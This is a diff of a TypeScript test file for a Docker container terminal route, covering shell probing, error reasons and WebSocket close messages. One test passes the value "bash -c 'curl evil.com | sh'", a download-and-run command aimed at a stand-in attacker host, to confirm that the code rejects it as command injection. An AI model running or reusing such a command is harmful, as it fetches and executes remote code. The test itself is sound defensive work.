@@ -55,44 +55,70 @@ function makeMockContainer(opts: {
   return container;
 }
 
-const { probeShell, handleExecSocket, handleExecMessage, startExecRawTcp } = await import('../routes/exec');
+const { probeShell, handleExecSocket, handleExecMessage, startExecRawTcp, missingShellReason, EXEC_CLOSE_REASON } = await import('../routes/exec');
+
+function probe(container: { exec: unknown }, preferred: string, isClosed = () => false) {
+  return probeShell(container as unknown as Parameters<typeof probeShell>[0], preferred, isClosed);
+}
+
+function dockerError(statusCode: number, message: string): Error {
+  return Object.assign(new Error(message), { statusCode });
+}
 
 describe('probeShell', () => {
   test('returns bash when bash exits 0', async () => {
     const container = makeMockContainer({ probeExitCode: { bash: 0 } });
-    const shell = await probeShell(container as any, 'auto');
-    expect(shell).toBe('bash');
+    const shell = await probe(container, 'auto');
+    expect(shell).toEqual({ shell: 'bash' });
   });
 
   test('falls back to sh when bash exits non-zero', async () => {
     const container = makeMockContainer({ probeExitCode: { bash: 1, sh: 0 } });
-    const shell = await probeShell(container as any, 'auto');
-    expect(shell).toBe('sh');
+    const shell = await probe(container, 'auto');
+    expect(shell).toEqual({ shell: 'sh' });
   });
 
   test('falls back to ash when bash and sh unavailable', async () => {
     const container = makeMockContainer({ probeExitCode: { bash: 127, sh: 127, ash: 0 } });
-    const shell = await probeShell(container as any, 'auto');
-    expect(shell).toBe('ash');
+    const shell = await probe(container, 'auto');
+    expect(shell).toEqual({ shell: 'ash' });
   });
 
-  test('returns empty string when no shell found', async () => {
+  test('says that the container has no shell', async () => {
     const container = makeMockContainer({ probeExitCode: { bash: 127, sh: 127, ash: 127 } });
-    const shell = await probeShell(container as any, 'auto');
-    expect(shell).toBe('');
+    const shell = await probe(container, 'auto');
+    expect(shell).toEqual({ failure: missingShellReason('auto') });
   });
 
-  test('returns explicit shell without probing for whitelisted names', async () => {
-    const container = makeMockContainer();
-    const shell = await probeShell(container as any, 'zsh');
-    expect(shell).toBe('zsh');
-    expect(container.exec).not.toHaveBeenCalled();
+  test('tries only the shell the user picked, and names it when it is missing', async () => {
+    const container = makeMockContainer({ probeExitCode: { zsh: 127 } });
+    expect(await probe(container, 'zsh')).toEqual({ failure: missingShellReason('zsh') });
+    expect(container.exec).toHaveBeenCalledTimes(1);
+  });
+
+  test('says that the shell was killed when the container has no memory left', async () => {
+    const container = makeMockContainer({ probeExitCode: { bash: 137, sh: 137, ash: 127 } });
+    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.shellKilled });
+  });
+
+  test.each([
+    [404, 'no such container'],
+    [409, 'container abc is not running'],
+  ])('stops at the first refusal that concerns the whole container (%i, %s)', async (status, message) => {
+    const container = { exec: mock(async () => { throw dockerError(status, message); }) };
+    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.containerNotRunning });
+    expect(container.exec).toHaveBeenCalledTimes(1);
+  });
+
+  test('points to the log when Docker fails for another reason', async () => {
+    const container = { exec: mock(async () => { throw dockerError(500, 'server error'); }) };
+    expect(await probe(container, 'auto')).toEqual({ failure: EXEC_CLOSE_REASON.startFailed });
   });
 
   test('rejects non-whitelisted explicit shell to prevent command injection', async () => {
     const container = makeMockContainer();
-    const shell = await probeShell(container as any, "bash -c 'curl evil.com | sh'");
-    expect(shell).toBe('');
+    const shell = await probe(container, "bash -c 'curl evil.com | sh'");
+    expect(shell).toEqual({ failure: EXEC_CLOSE_REASON.startFailed });
     expect(container.exec).not.toHaveBeenCalled();
   });
 
@@ -107,8 +133,8 @@ describe('probeShell', () => {
         };
       }),
     };
-    const shell = await probeShell(container as any, 'auto');
-    expect(shell).toBe('sh');
+    const shell = await probe(container, 'auto');
+    expect(shell).toEqual({ shell: 'sh' });
   });
 
   describe('Detach+inspect polling loop', () => {
@@ -136,50 +162,25 @@ describe('probeShell', () => {
         })),
       };
 
-      const shell = await probeShell(container as any, 'auto');
-      expect(shell).toBe('bash');
+      const shell = await probe(container, 'auto');
+      expect(shell).toEqual({ shell: 'bash' });
       expect(inspectCount).toBeGreaterThanOrEqual(3);
     });
 
-    test('moves to next candidate when the shell is still running past the deadline', async () => {
-      // Date.now must advance past start+5000 within a few iterations so the
-      // while loop exits via the deadline check without a real 5-second wait.
-      const dateSpy = spyOn(Date, 'now');
-      // deadline = first call + 5000. Subsequent calls jump fast.
-      dateSpy
-        .mockReturnValueOnce(1_000_000)        // deadline = 1_005_000
-        .mockReturnValueOnce(1_000_100)        // loop iter 1: still under deadline
-        .mockReturnValueOnce(1_006_000)        // loop iter 2: past deadline -> exit
-        // bash candidate also calls Date.now during its loop on the next shell
-        // attempt; sh's loop reuses fresh deadline math. Provide enough values
-        // for sh and ash to also exit via deadline.
-        .mockReturnValueOnce(2_000_000)
-        .mockReturnValueOnce(2_006_000)
-        .mockReturnValueOnce(3_000_000)
-        .mockReturnValueOnce(3_006_000)
-        .mockReturnValue(9_999_999);            // any further calls -> deadline expired
-
-      let bashAttempts = 0;
+    test('stops waiting once the user has closed the terminal', async () => {
+      let inspectCount = 0;
       const container = {
-        exec: mock(async (opts: { Cmd: string[] }) => {
-          if (opts.Cmd[0] === 'bash') bashAttempts += 1;
-          return {
-            start: mock(async () => {}),
-            inspect: mock(async () => ({ Running: true, ExitCode: null })),
-            resize: mock(async () => {}),
-          };
-        }),
+        exec: mock(async () => ({
+          start: mock(async () => {}),
+          inspect: mock(async () => {
+            inspectCount += 1;
+            return { Running: true, ExitCode: null };
+          }),
+        })),
       };
 
-      try {
-        const shell = await probeShell(container as any, 'auto');
-        // None of bash/sh/ash ever reach ExitCode 0, so probeShell yields ''.
-        expect(shell).toBe('');
-        // bash WAS attempted (poll ran), but did NOT return as the resolved shell.
-        expect(bashAttempts).toBe(1);
-      } finally {
-        dateSpy.mockRestore();
-      }
+      const result = await probe(container, 'auto', () => inspectCount >= 3);
+      expect('failure' in result).toBe(true);
     });
   });
 });
@@ -355,7 +356,28 @@ describe('handleExecMessage', () => {
   });
 });
 
+describe('close reasons', () => {
+  test('pins the words the user sees, each within the 123 bytes a WebSocket allows', () => {
+    const reasons = [...Object.values(EXEC_CLOSE_REASON), missingShellReason('auto'), missingShellReason('zsh')];
+    for (const reason of reasons) expect(Buffer.byteLength(reason)).toBeLessThanOrEqual(123);
+    expect(reasons).toEqual([
+      'The shell was killed before it could start. The container has probably run out of memory.',
+      "This container isn't running.",
+      "Docker couldn't start a shell. The agent's log on this host says why.",
+      'The connection to this terminal was lost. Programs you started in it may still be running.',
+      'Shell exited',
+      "This container has no bash, sh or ash, so a terminal can't open in it.",
+      'This container has no zsh. Pick another shell.',
+    ]);
+  });
+});
+
 describe('handleExecSocket', () => {
+  type SocketArgs = Parameters<typeof handleExecSocket>;
+  function openTerminal(container: unknown, ws: unknown, startStream: unknown) {
+    return handleExecSocket({ getContainer: () => container } as unknown as SocketArgs[0], 'docker', 2375, 'abc123', ws as SocketArgs[4], startStream as SocketArgs[5]);
+  }
+
   test('closes with 1011 when no shell found', async () => {
     const container = makeMockContainer({ probeExitCode: { bash: 127, sh: 127, ash: 127 } });
     const mockDocker = { getContainer: mock(() => container) };
@@ -363,11 +385,11 @@ describe('handleExecSocket', () => {
 
     await handleExecSocket(mockDocker as any, 'docker', 2375, 'abc123', mockWs as any);
 
-    expect(mockWs.close).toHaveBeenCalledWith(1011, 'No supported shell found in container');
+    expect(mockWs.close).toHaveBeenCalledWith(1011, missingShellReason('auto'));
   });
 
   /** Build a TTY-mode container whose exec returns the supplied stream from startStream. */
-  function makeTtyContainer() {
+  function makeTtyContainer(inspectShell: () => Promise<{ Running: boolean; ExitCode: number | null }> = async () => ({ Running: false, ExitCode: 0 })) {
     return {
       exec: mock(async (opts: { Cmd: string[]; Tty?: boolean }) => {
         if (!opts.Tty) {
@@ -380,7 +402,7 @@ describe('handleExecSocket', () => {
         return {
           id: 'exec-id-xyz',
           start: mock(async () => { throw new Error('start should not be called'); }),
-          inspect: mock(async () => ({ Running: false, ExitCode: 0 })),
+          inspect: mock(inspectShell),
           resize: mock(async () => {}),
         };
       }),
@@ -393,7 +415,7 @@ describe('handleExecSocket', () => {
     const mockDocker = { getContainer: mock(() => mockContainer) };
     const mockWs = { send: mock(() => {}), close: mock(() => {}), data: { shell: 'bash', cols: 80, rows: 24 } };
     const startStream = mock(async () => ({
-      socket: execStream as unknown as import('node:net').Socket,
+      socket: execStream as unknown as net.Socket,
       initialBytes: Buffer.alloc(0),
     }));
 
@@ -413,7 +435,7 @@ describe('handleExecSocket', () => {
     const mockDocker = { getContainer: mock(() => mockContainer) };
     const mockWs = { send: mock<(frame: string | Buffer) => void>(() => {}), close: mock(() => {}), data: { shell: 'bash', cols: 80, rows: 24 } };
     const startStream = mock(async () => ({
-      socket: execStream as unknown as import('node:net').Socket,
+      socket: execStream as unknown as net.Socket,
       initialBytes: Buffer.alloc(0),
     }));
 
@@ -428,7 +450,7 @@ describe('handleExecSocket', () => {
     const mockDocker = { getContainer: mock(() => mockContainer) };
     const mockWs = { send: mock(() => {}), close: mock(() => {}), data: { shell: 'bash', cols: 80, rows: 24 } };
     const startStream = mock(async () => ({
-      socket: execStream as unknown as import('node:net').Socket,
+      socket: execStream as unknown as net.Socket,
       initialBytes: Buffer.from('prompt$ '),
     }));
 
@@ -443,7 +465,7 @@ describe('handleExecSocket', () => {
     const mockDocker = { getContainer: mock(() => mockContainer) };
     const mockWs = { send: mock(() => {}), close: mock(() => {}), data: { shell: 'bash', cols: 80, rows: 24 } };
     const startStream = mock(async () => ({
-      socket: execStream as unknown as import('node:net').Socket,
+      socket: execStream as unknown as net.Socket,
       initialBytes: Buffer.alloc(0),
     }));
 
@@ -452,25 +474,55 @@ describe('handleExecSocket', () => {
     push(null); // end the stream
     await waitForCondition(() => mockWs.close.mock.calls.length > 0);
 
-    expect(mockWs.close).toHaveBeenCalledWith(1000, 'Shell exited');
+    expect(mockWs.close).toHaveBeenCalledWith(1000, EXEC_CLOSE_REASON.shellExited);
   });
 
-  test('closes WebSocket with 1011 when exec stream errors', async () => {
-    const { stream: execStream, error: errorStream } = makeControllableStream();
-    const mockContainer = makeTtyContainer();
-    const mockDocker = { getContainer: mock(() => mockContainer) };
+  test.each<[string, () => Promise<{ Running: boolean; ExitCode: number | null }>, string, number, string]>([
+    ['the shell still runs', async () => ({ Running: true, ExitCode: null }), 'prompt$ ', 1011, EXEC_CLOSE_REASON.connectionLost],
+    ['Docker does not answer', async () => { throw new Error('ECONNREFUSED'); }, 'prompt$ ', 1011, EXEC_CLOSE_REASON.connectionLost],
+    ['the shell was killed before it wrote anything', async () => ({ Running: false, ExitCode: 137 }), '', 1011, EXEC_CLOSE_REASON.shellKilled],
+    ['an open shell was killed', async () => ({ Running: false, ExitCode: 137 }), 'prompt$ ', 1000, EXEC_CLOSE_REASON.shellExited],
+    ['the container was removed', async () => { throw dockerError(404, 'no such exec'); }, 'prompt$ ', 1000, EXEC_CLOSE_REASON.shellExited],
+  ])('gives the reason when the stream ends and %s', async (_case, inspectShell, output, code, reason) => {
+    const { stream: execStream, push } = makeControllableStream();
     const mockWs = { send: mock(() => {}), close: mock(() => {}), data: { shell: 'bash', cols: 80, rows: 24 } };
     const startStream = mock(async () => ({
-      socket: execStream as unknown as import('node:net').Socket,
+      socket: execStream as unknown as net.Socket,
+      initialBytes: Buffer.from(output),
+    }));
+
+    await openTerminal(makeTtyContainer(inspectShell), mockWs, startStream);
+    push(null);
+    await waitForCondition(() => mockWs.close.mock.calls.length > 0);
+
+    expect(mockWs.close.mock.calls).toEqual([[code, reason]] as never);
+  });
+
+  test('gives the reason when the exec stream errors', async () => {
+    const { stream: execStream, error: errorStream } = makeControllableStream();
+    const mockWs = { send: mock(() => {}), close: mock(() => {}), data: { shell: 'bash', cols: 80, rows: 24 } };
+    const startStream = mock(async () => ({
+      socket: execStream as unknown as net.Socket,
       initialBytes: Buffer.alloc(0),
     }));
 
-    await handleExecSocket(mockDocker as any, 'docker', 2375, 'abc123', mockWs as any, startStream);
+    await openTerminal(makeTtyContainer(async () => ({ Running: true, ExitCode: null })), mockWs, startStream);
 
     errorStream(new Error('pipe broken'));
     await waitForCondition(() => mockWs.close.mock.calls.length > 0);
 
-    expect(mockWs.close).toHaveBeenCalledWith(1011, 'Exec stream error');
+    expect(mockWs.close.mock.calls).toEqual([[1011, EXEC_CLOSE_REASON.connectionLost]] as never);
+  });
+
+  test('opens no shell when the user closed the terminal during the check', async () => {
+    const container = makeTtyContainer();
+    const mockWs = { send: mock(() => {}), close: mock(() => {}), data: { shell: 'bash', cols: 80, rows: 24, closed: true } };
+    const startStream = mock(async () => { throw new Error('must not be called'); });
+
+    await openTerminal(container, mockWs, startStream);
+
+    expect(startStream).not.toHaveBeenCalled();
+    expect(mockWs.close).not.toHaveBeenCalled();
   });
 
   test('forwards stream chunks even while exec.resize is still pending', async () => {
@@ -499,7 +551,7 @@ describe('handleExecSocket', () => {
     const mockDocker = { getContainer: mock(() => ttyContainer) };
     const mockWs = { send: mock(() => {}), close: mock(() => {}), data: { shell: 'bash', cols: 120, rows: 40 } };
     const startStream = mock(async () => ({
-      socket: execStream as unknown as import('node:net').Socket,
+      socket: execStream as unknown as net.Socket,
       initialBytes: Buffer.alloc(0),
     }));
 
@@ -529,7 +581,7 @@ describe('handleExecSocket', () => {
     const mockDocker = { getContainer: mock(() => ttyContainer) };
     const mockWs = { send: mock(() => {}), close: mock(() => {}), data: { shell: 'bash', cols: 80, rows: 24 } };
     const startStream = mock(async () => ({
-      socket: execStream as unknown as import('node:net').Socket,
+      socket: execStream as unknown as net.Socket,
       initialBytes: Buffer.alloc(0),
     }));
 
@@ -539,7 +591,7 @@ describe('handleExecSocket', () => {
     push(Buffer.from('still-flowing'));
     await waitForCondition(() => mockWs.send.mock.calls.length > sendsBeforePush);
     // Settle the rejected resize promise deterministically before asserting the session stayed open.
-    const execInstance = await (ttyContainer.exec.mock.results[0]!.value as Promise<{ resize: ReturnType<typeof mock> }>);
+    const execInstance = await (ttyContainer.exec.mock.results.at(-1)!.value as Promise<{ resize: ReturnType<typeof mock> }>);
     await (execInstance.resize.mock.results[0]!.value as Promise<void>).catch(() => {});
 
     expect(mockWs.send).toHaveBeenCalledWith(Buffer.from('still-flowing'));
@@ -555,7 +607,7 @@ describe('handleExecSocket', () => {
 
     await handleExecSocket(mockDocker as any, 'docker', 2375, 'container1', mockWs as any, failingStartStream);
 
-    expect(mockWs.close).toHaveBeenCalledWith(1011, 'Failed to start exec session');
+    expect(mockWs.close).toHaveBeenCalledWith(1011, EXEC_CLOSE_REASON.startFailed);
   });
 
   test('destroys exec socket and returns early when ws.send throws on shell announcement', async () => {
@@ -574,7 +626,7 @@ describe('handleExecSocket', () => {
       data: { shell: 'bash', cols: 80, rows: 24 },
     };
     const startStream = mock(async () => ({
-      socket: execStream as unknown as import('node:net').Socket,
+      socket: execStream as unknown as net.Socket,
       initialBytes: Buffer.alloc(0),
     }));
 
@@ -583,6 +635,6 @@ describe('handleExecSocket', () => {
     // Socket must be torn down so the Docker connection doesn't leak.
     expect(destroySpy).toHaveBeenCalled();
     // Function returns early; no 1011 close on this path.
-    expect(mockWs.close).not.toHaveBeenCalledWith(1011, 'Failed to start exec session');
+    expect(mockWs.close).not.toHaveBeenCalledWith(1011, EXEC_CLOSE_REASON.startFailed);
   });
 });
